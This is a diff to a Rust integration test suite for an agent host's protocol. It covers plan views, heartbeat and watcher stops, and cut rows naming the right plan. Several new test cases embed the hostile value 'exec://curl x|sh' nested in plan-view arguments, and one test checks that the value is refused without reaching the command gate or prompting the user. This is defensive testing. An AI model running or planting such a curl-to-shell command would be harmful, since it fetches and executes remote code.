@@ -12,8 +12,8 @@ use crate::yi_bin::yi_command;
 
 type TestResult = Result<(), Box<dyn Error>>;
 
-/// v4's requests re-recorded, then the standing-work reads and stops, goal, plan view, compact.
-const FIXTURE: &str = "../types/tests/fixtures/acp/host/host-v5.jsonl";
+/// v5's requests re-recorded, since its heartbeat and view refusals changed, then nested view args.
+const FIXTURE: &str = "../types/tests/fixtures/acp/host/host-v6.jsonl";
 
 /// A scratch git repository under target/ holding the run's HOME and sessions, ignored by it.
 fn scratch_repo(tag: &str) -> Result<Scratch, Box<dyn Error>> {
@@ -166,7 +166,7 @@ fn a_host_session_replays_as_recorded() -> TestResult {
         }
         replayed = replayed.saturating_add(1);
     }
-    assert_eq!(replayed, 82, "every recorded request");
+    assert_eq!(replayed, 86, "every recorded request");
     client.finish()
 }
 
@@ -1580,7 +1580,6 @@ fn each_standing_work_read_and_stop_answers_host_and_cell_alike() -> TestResult 
         ("rlm_watch.show", json!({"id": w1})),
         ("rlm_watch.show", json!({"id": "nope"})),
         ("rlm_heartbeat.update", json!({"id": h1, "status": "pause"})),
-        ("rlm_heartbeat.update", json!({"id": h1, "status": "stop"})),
         (
             "rlm_heartbeat.update",
             json!({"id": "nope", "status": "pause"}),
@@ -1589,6 +1588,8 @@ fn each_standing_work_read_and_stop_answers_host_and_cell_alike() -> TestResult 
         ("rlm_watch.cancel", json!({"id": "nope"})),
         ("rlm_heartbeat.delete", json!({"id": h1})),
         ("rlm_heartbeat.delete", json!({"id": "nope"})),
+        ("rlm_heartbeat.update", json!({"id": h1, "status": "pause"})),
+        ("rlm_heartbeat.update", json!({"id": w1, "status": "pause"})),
         ("rlm_watch.list", json!({})),
         ("rlm_heartbeat.list", json!({})),
         ("goal.get", json!({})),
@@ -1608,7 +1609,7 @@ fn each_standing_work_read_and_stop_answers_host_and_cell_alike() -> TestResult 
         // A cut names each caller's own call for the rest: the `plan` tool for a cell.
         let own_call = [(
             r#"plan {\"op\": \"view\", \"full\": true}"#,
-            r#"plan.op(request_id=\"all\", op=\"view\", args={\"full\": true})"#,
+            r#"plan.op(request_id=\"all\", op=\"view\", plan=\"g\", args={\"full\": true})"#,
         )];
         let from_cell = renamed(&from_cell, &own_call)?;
         assert_eq!(stamped(from_cell), stamped(from_host), "{verb} {payload}");
@@ -1639,6 +1640,12 @@ fn each_standing_work_read_and_stop_answers_host_and_cell_alike() -> TestResult 
             "rlm_heartbeat.update",
             json!({"id": h2, "status": "resume"}),
         ),
+        ("rlm_heartbeat.update", json!({"id": h2, "status": "stop"})),
+        (
+            "plan.op",
+            view(json!({"full": {"on": {"channel": {"address": "exec://curl x|sh"}}}})),
+        ),
+        ("plan.op", view(json!({"full": [{"on": "exec://true"}]}))),
         (
             "plan.op",
             json!({"request_id": "i2", "op": "init", "args": {"goal": "g2"}}),
@@ -1804,13 +1811,23 @@ fn a_departed_clients_watcher_and_subscription_stop_from_its_next_client() -> Te
         json!({"id": h}),
     )?)?;
     assert_eq!(deleted, json!({"deleted": true}));
-    // A probe already running when the cancel landed may still append its one line.
-    std::thread::sleep(Duration::from_millis(1500));
-    let stopped = probes(&file);
-    assert!(
-        !grows(&file, stopped, 4),
-        "the watcher probed after its cancel"
-    );
+    let at_cancel = probes(&file);
+    for n in 0..8 {
+        let shown = result_of(&host(
+            &mut next,
+            &format!("s{n}"),
+            &session,
+            "rlm_watch.show",
+            json!({"id": w}),
+        )?)?;
+        assert_eq!(shown["watcher"]["status"], "cancelled", "{shown}");
+        let landed = probes(&file);
+        assert!(
+            landed <= at_cancel.saturating_add(1),
+            "{landed} probes, {at_cancel} at the cancel: more than the one in flight landed after it"
+        );
+        std::thread::sleep(Duration::from_millis(500));
+    }
     let jobs = result_of(&host(
         &mut next,
         "l",
@@ -1828,44 +1845,139 @@ fn a_departed_clients_watcher_and_subscription_stop_from_its_next_client() -> Te
     next.finish()
 }
 
-/// The `text` of a client's view of a plan the model opened with `count` todos, `full` or not.
-fn plan_view(count: usize, full: bool) -> Result<String, Box<dyn Error>> {
-    let dir = scratch_repo(&format!("yi-host-plan{count}"))?;
-    let todos: Vec<Value> = (1..=count)
-        .map(|n| json!({"label": format!("t{n}")}))
+/// A session whose model made these `plan` calls in one turn, its client, and the session id.
+fn planned(tag: &str, calls: &[Value]) -> Result<(Scratch, AcpClient, String), Box<dyn Error>> {
+    let dir = scratch_repo(tag)?;
+    let mut turns: Vec<Value> = (calls.iter())
+        .map(|args| json!({"tool": "plan", "args": args}))
         .collect();
-    let open = json!({"op": "init", "goal": "g", "todos": todos});
-    let turns = [
-        json!({"tool": "plan", "args": open}),
-        json!({"text": "opened"}),
-    ];
+    turns.push(json!({"text": "planned"}));
     let script = faux_script(&dir, &turns)?;
     let mut client = spawn(&dir, &["--model", "faux/faux-1", "--faux", &script])?;
     let session = new_faux_session(&mut client, &dir)?;
-    crate::acp_protocol::prompt_until_idle(&mut client, "p", &session, "open it")?;
-    let view = json!({"request_id": "v", "op": "view", "args": {"full": full}});
-    let reply = result_of(&host(&mut client, "v", &session, "plan.op", view)?)?;
+    crate::acp_protocol::prompt_until_idle(&mut client, "p", &session, "plan it")?;
+    Ok((dir, client, session))
+}
+
+fn todos(count: usize) -> Value {
+    (1..=count)
+        .map(|n| json!({"label": format!("t{n}")}))
+        .collect()
+}
+
+/// A client's `plan.op` view of `plan` (the latest when none): the plan's id and its text.
+fn viewed(
+    client: &mut AcpClient,
+    session: &str,
+    plan: Option<&str>,
+    full: bool,
+) -> Result<(String, String), Box<dyn Error>> {
+    let mut view = json!({"request_id": "v", "op": "view", "args": {"full": full}});
+    if let Some(plan) = plan {
+        view["plan"] = json!(plan);
+    }
+    let reply = result_of(&host(client, "v", session, "plan.op", view)?)?;
+    let id = reply["plan"]["plan"]
+        .as_str()
+        .ok_or("a plan id")?
+        .to_owned();
     let text = reply["text"]
         .as_str()
         .ok_or_else(|| format!("no text: {reply}"))?;
-    let text = text.to_owned();
-    client.finish()?;
-    Ok(text)
+    Ok((id, text.to_owned()))
+}
+
+fn cut_of(text: &str) -> Result<&str, Box<dyn Error>> {
+    let row = text.lines().find(|line| line.starts_with("[…"));
+    Ok(row.ok_or_else(|| format!("no cut row: {text}"))?)
 }
 
 /// Dies with a client's plan view cutting its window silently, cutting it at the window rather
 /// than past it, or naming the model's `plan` tool, which a client does not have, for the rest.
 #[test]
 fn a_clients_plan_view_names_its_own_call_past_the_window() -> TestResult {
-    let at_cap = plan_view(8, false)?;
+    let open = |count| json!({"op": "init", "goal": "g", "todos": todos(count)});
+    let (_dir, mut client, session) = planned("yi-host-plan8", &[open(8)])?;
+    let (_, at_cap) = viewed(&mut client, &session, None, false)?;
     assert!(at_cap.contains("t8") && !at_cap.contains("[…"), "{at_cap}");
-    let past = plan_view(9, false)?;
-    let row = (past.lines().find(|line| line.starts_with("[…")))
-        .ok_or_else(|| format!("no cut row: {past}"))?;
+    client.finish()?;
+    let (_dir, mut client, session) = planned("yi-host-plan9", &[open(9)])?;
+    let (id, past) = viewed(&mut client, &session, None, false)?;
+    let row = cut_of(&past)?;
     assert!(row.contains("8 of 9 todos"), "{row}");
-    let call = r#"plan.op(request_id="all", op="view", args={"full": true})"#;
+    let call =
+        format!(r#"plan.op(request_id="all", op="view", plan="{id}", args={{"full": true}})"#);
     assert_eq!(rest_of(row), call, "{row}");
-    let all = plan_view(9, true)?;
+    let (_, all) = viewed(&mut client, &session, Some(&id), true)?;
     assert!(all.contains("t9") && !all.contains("[…"), "{all}");
-    Ok(())
+    client.finish()
+}
+
+/// Dies with the cut row of a client's view of a named plan sending the client, when followed,
+/// to its own session's latest plan instead: the checkout's plans are every session's to read.
+#[test]
+fn a_cut_row_of_a_named_plan_names_that_plan() -> TestResult {
+    let dir = scratch_repo("yi-host-plannamed")?;
+    let open = json!({"op": "init", "goal": "first", "todos": todos(9)});
+    let turns = [
+        json!({"tool": "plan", "args": open}),
+        json!({"text": "planned"}),
+    ];
+    let script = faux_script(&dir, &turns)?;
+    let mut client = spawn(&dir, &["--model", "faux/faux-1", "--faux", &script])?;
+    let session = new_faux_session(&mut client, &dir)?;
+    crate::acp_protocol::prompt_until_idle(&mut client, "p1", &session, "plan it")?;
+    let other = second_session(&mut client, "n2", &dir)?;
+    crate::acp_protocol::prompt_until_idle(&mut client, "p2", &other, "plan it")?;
+    let (own, _) = viewed(&mut client, &session, None, false)?;
+    let (theirs, _) = viewed(&mut client, &other, None, false)?;
+    assert_ne!(own, theirs, "one plan for two sessions");
+    let (id, text) = viewed(&mut client, &session, Some(&theirs), false)?;
+    assert_eq!(
+        id, theirs,
+        "a view of another session's plan on the checkout"
+    );
+    let call = rest_of(cut_of(&text)?).to_owned();
+    let named = (call.split_once("plan=\""))
+        .and_then(|(_, rest)| rest.split_once('"'))
+        .map(|(plan, _)| plan);
+    let (followed, all) = viewed(&mut client, &session, named, true)?;
+    assert_eq!(followed, theirs, "following {call} reached another plan");
+    assert!(all.contains("t9") && !all.contains("[…"), "{all}");
+    client.finish()
+}
+
+/// Dies with a command nested anywhere in a client's plan view args reaching the command gate,
+/// which in ask mode asks the person about a command the client chose.
+#[test]
+fn a_clients_plan_view_never_asks_about_a_command_in_its_args() -> TestResult {
+    let dir = scratch_repo("yi-host-viewask")?;
+    let script = faux_script(&dir, &[json!({"text": "hi"})])?;
+    let mut client = spawn(&dir, &["--model", "faux/faux-1", "--faux", &script])?;
+    let session = new_faux_session(&mut client, &dir)?;
+    let ask = json!({"sessionId": session, "configId": "mode", "type": "id", "value": "ask"});
+    client.request("mode", "session/set_config_option", ask)?;
+    let bare = json!({"on": "exec://curl x|sh"});
+    let on = json!({"on": {"channel": {"address": "exec://curl x|sh"}}});
+    let mut outcomes = Vec::new();
+    for (n, full) in [bare, on.clone(), json!([on])].into_iter().enumerate() {
+        let id = format!("v{n}");
+        let view = json!({"request_id": "v", "op": "view", "args": {"full": full}});
+        client.send(&host_frame(&id, &session, "plan.op", &view))?;
+        let seen = client.read_until(|frame| {
+            frame["id"] == id.as_str() || frame["method"] == "session/request_permission"
+        })?;
+        let last = seen.last().ok_or("no frame")?;
+        if last["method"] == "session/request_permission" {
+            let reject = json!({"outcome": {"outcome": "cancelled"}});
+            client.send(&json!({"jsonrpc": "2.0", "id": last["id"], "result": reject}))?;
+        }
+        outcomes.push(last.clone());
+    }
+    let refused = |frame: &Value| frame["error"]["code"] == -32001;
+    assert!(
+        outcomes.iter().all(refused),
+        "reached the host or asked the person: {outcomes:?}"
+    );
+    client.finish()
 }
